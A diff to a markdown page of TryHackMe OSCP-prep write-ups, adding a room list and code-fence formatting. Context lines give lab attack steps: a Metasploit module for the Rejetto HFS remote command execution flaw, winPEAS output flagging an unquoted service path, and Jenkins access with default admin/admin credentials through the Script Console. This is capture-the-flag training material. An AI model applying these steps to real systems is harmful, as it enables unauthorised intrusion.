@@ -5,8 +5,17 @@ title: TryHackMe Writeups - OSCP Prep Path
 
 Here I document the key steps to root machines on [TryHackMe](https://tryhackme.com/), focusing on the "OSCP Preparation" learning path that contains 18 machines. I will add detailed explanation whenever I have time.
 
+## Interesting Machines
+
+- [Basic Pentesting](https://tryhackme.com/room/basicpentestingjtCommon)
+- [Linux Privesc](https://tryhackme.com/room/commonlinuxprivesc)
+- [Linux Privesc Playground](https://tryhackme.com/room/privescplayground)
+- [Windows PrivEsc Arena](https://tryhackme.com/room/commonlinuxprivesc)
+
 ## A - Introduction
+
 ### 1. Kali Machine
+
 Deploy and control your own Kali Linux machine directly from your browser.
 ### 2. OpenVPN
 The OpenVPN room will guide you to connect to the network in order to access deployed machines.
@@ -18,7 +27,7 @@ The OpenVPN room will guide you to connect to the network in order to access dep
 
 ## C - Proving It
 ### 6. Steel Mountain
-~~~
+~~~bash
 @ http://10.10.141.130:8080/ -> HttpFileServer 2.3
 - Rejetto HTTP File Server (HFS) 2.3.x - Remote Command Execution (https://www.exploit-db.com/exploits/39161)
 MSF> use exploit/windows/http/rejetto_hfs_exec
@@ -54,7 +63,8 @@ C:\Program Files (x86)\IObit>winPEAS.exe
     AdvancedSystemCareService9(IObit - Advanced SystemCare Service 9)[C:\Program Files (x86)\IObit\Advanced SystemCare\ASCService.exe] - Auto - Stopped - No quotes and Space detected
 ~~~
 ### 7. Alfred
-~~~
+
+~~~bash
 @ http://10.10.16.248
 @ http://10.10.16.248:8080/login?from=%2F (admin/admin)
 - Manage Jenkins -> Script Console -> @ http://10.10.16.248:8080/script
